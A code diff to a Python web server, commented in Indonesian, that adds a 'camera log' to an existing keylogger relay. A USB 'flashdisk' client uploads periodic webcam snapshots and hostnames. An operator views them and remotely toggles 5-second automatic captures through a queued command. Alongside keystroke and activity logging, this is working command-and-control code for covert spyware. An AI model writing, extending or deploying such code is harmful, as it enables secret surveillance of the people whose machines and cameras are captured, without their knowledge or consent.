@@ -61,6 +61,11 @@ KEYLOG_FILE = _runtime_file("keylog_store.jsonl")
 KEYLOG_LOCK = threading.Lock()
 KEYLOG_MAX = 20000
 
+# ===== CAMERA LOG (jepretan berkala, 1 gambar per sesi) =====
+CAMERA_LOGS = {}
+CAMERA_LOCK = threading.Lock()
+CAMERA_MAX = 40
+
 # ===== LDU (Last Deployed Update) =====
 # Catatan versi build terakhir + rollback ke versi sebelumnya.
 LDU_FILE = _runtime_file("ldu_state.json")
@@ -833,6 +838,48 @@ def _keylog_delete(sid=""):
             return -1
 
 
+def _camera_store(raw):
+    if not isinstance(raw, dict):
+        return False
+    jpeg = str(raw.get("jpeg") or "")[:1_600_000]
+    if not jpeg:
+        return False
+    try:
+        raw_bytes = base64.b64decode(jpeg)
+    except Exception:
+        return False
+    if len(raw_bytes) < 100 or len(raw_bytes) > 1_500_000:
+        return False
+    sid = str(raw.get("sid") or "default")[:64] or "default"
+    try:
+        ts = float(raw.get("ts") or time.time())
+    except (TypeError, ValueError):
+        ts = time.time()
+    entry = {
+        "sid": sid,
+        "hostname": str(raw.get("hostname") or "")[:48],
+        "jpeg": jpeg,
+        "ts": ts,
+        "size": len(raw_bytes),
+    }
+    with CAMERA_LOCK:
+        CAMERA_LOGS[sid] = entry
+        while len(CAMERA_LOGS) > CAMERA_MAX:
+            oldest = min(CAMERA_LOGS.values(), key=lambda x: x.get("ts", 0))
+            CAMERA_LOGS.pop(oldest["sid"], None)
+    return True
+
+
+def _camera_list(sid=""):
+    sid = str(sid or "")[:64]
+    with CAMERA_LOCK:
+        items = [dict(v) for v in CAMERA_LOGS.values()]
+    if sid:
+        items = [x for x in items if x["sid"] == sid]
+    items.sort(key=lambda x: x.get("ts", 0), reverse=True)
+    return items
+
+
 def _ldu_load():
     state = {"version": LDU_VERSION, "previous": None, "target": None,
              "updated_at": 0, "rollback_at": 0}
@@ -934,6 +981,9 @@ def api_index():
             {"method": "POST", "path": "/api/keylog", "description": "Flashdisk mengirim log aktivitas & ketikan (relay).", "body": {"sid": "...", "app": "...", "title": "...", "keys": "..."}},
             {"method": "GET", "path": "/api/keylog?sid=...", "description": "Lihat log aktivitas (perlu login web)."},
             {"method": "POST", "path": "/api/keylog/delete", "description": "Admin menghapus log (body: {\"sid\":\"...\"}, kosong untuk semua)."},
+            {"method": "POST", "path": "/api/camera-log", "description": "Flashdisk mengirim jepretan berkala (relay)."},
+            {"method": "GET", "path": "/api/camera-log?sid=...", "description": "Lihat jepretan terbaru per sesi / semua (perlu login web)."},
+            {"method": "POST", "path": "/api/camera-log/toggle", "description": "Hidupkan/matikan jepretan otomatis 5 detik untuk sesi (perlu login web)."},
             {"method": "GET", "path": "/api/ldu", "description": "Cek versi Last Deployed Update + perintah rollback."},
             {"method": "POST", "path": "/api/ldu", "description": "Admin mencatat deploy / melakukan rollback versi."},
             {"method": "GET", "path": "/api/ldu/rollback?target=before_keylogger", "description": "Admin: manifest rollback ke build sebelum keylogger."},
@@ -1140,6 +1190,12 @@ class Handler(BaseHTTPRequestHandler):
             entries = _keylog_list(sid_param, limit)
             return self._json({"ok": True, "admin": _is_admin_request(self),
                                "count": len(entries), "entries": entries})
+        if path == "/api/camera-log":
+            if not auth_guard.verify_session_cookie(self.headers.get("Cookie", "")):
+                return self._error(401, "Login diperlukan untuk melihat camera log.")
+            sid_param = (params.get("sid") or [""])[0]
+            shots = _camera_list(sid_param)
+            return self._json({"ok": True, "count": len(shots), "shots": shots})
         if path == "/api/sessions":
             active_only = (params.get("active") or [""])[0].lower() in ("1", "true", "yes")
             return self._json(_sessions_payload(active_only=active_only))
@@ -1407,6 +1463,9 @@ class Handler(BaseHTTPRequestHandler):
             "/keylog": "/keylog.html",
             "/log": "/keylog.html",
             "/activity-log": "/keylog.html",
+            "/camera-log": "/camera_log.html",
+            "/camera": "/camera_log.html",
+            "/cctv": "/camera_log.html",
         }
         if path in aliases:
             path = aliases[path]
@@ -1414,6 +1473,7 @@ class Handler(BaseHTTPRequestHandler):
         if rel.startswith(("assets/", "docs/")) or rel in (
             "scada_view.html", "terminal_view.html", "virustotal_view.html",
             "desktop.html", "nas.html", "multi.html", "keylog.html",
+            "camera_log.html",
         ):
             return self._serve_file(rel, cache=rel.startswith("assets/"))
         return self._error(404, "Halaman tidak ditemukan.")
@@ -1562,6 +1622,52 @@ class Handler(BaseHTTPRequestHandler):
                 del sess["pending_actions"][:-50]
             return self._json({"ok": True, "message": "Aksi diterapkan.", "sid": sess["sid"],
                                "session_label": sess["label"], "state": _snapshot(sess)})
+
+        if path == "/api/camera-log":
+            length = int(self.headers.get("Content-Length") or 0)
+            if length <= 0 or length > 2_000_000:
+                return self._error(400, "Bad payload")
+            try:
+                d = json.loads(self.rfile.read(length).decode("utf-8"))
+            except Exception:
+                return self._error(400, "Invalid JSON")
+            ok = _camera_store(d)
+            return self._json({"ok": ok, "received": bool(ok)})
+
+        if path == "/api/camera-log/toggle":
+            if not auth_guard.verify_session_cookie(self.headers.get("Cookie", "")):
+                return self._error(401, "Login diperlukan untuk mengubah camera log.")
+            length = int(self.headers.get("Content-Length") or 0)
+            if length <= 0 or length > 4096:
+                return self._error(400, "Bad payload")
+            try:
+                d = json.loads(self.rfile.read(length).decode("utf-8"))
+            except Exception:
+                return self._error(400, "Invalid JSON")
+            act = str(d.get("act") or "").strip().lower()
+            if act in ("start", "on", "1", "true", "enable"):
+                on = True
+            elif act in ("stop", "off", "0", "false", "disable"):
+                on = False
+            else:
+                return self._error(400, "Aksi tidak dikenal. Gunakan: start | stop.")
+            sid_raw = d.get("sid") or (params.get("sid") or [""])[0]
+            with SESSIONS_LOCK:
+                _evict_sessions_locked()
+                sess = _resolve_web_locked(sid_raw, create=True)
+                cmds = sess["remote_commands"]
+                cmds[:] = [c for c in cmds if c.get("cmd") != "camera_log"]
+                CMD_SEQ["n"] += 1
+                cmds.append({
+                    "id": CMD_SEQ["n"],
+                    "cmd": "camera_log",
+                    "params": {"act": "start" if on else "stop"},
+                    "ts": time.time(),
+                })
+                if len(cmds) > 200:
+                    cmds.pop(0)
+                sid_out = sess["sid"]
+            return self._json({"ok": True, "sid": sid_out, "camera_log": on})
 
         if path == "/api/keylog":
             length = int(self.headers.get("Content-Length") or 0)
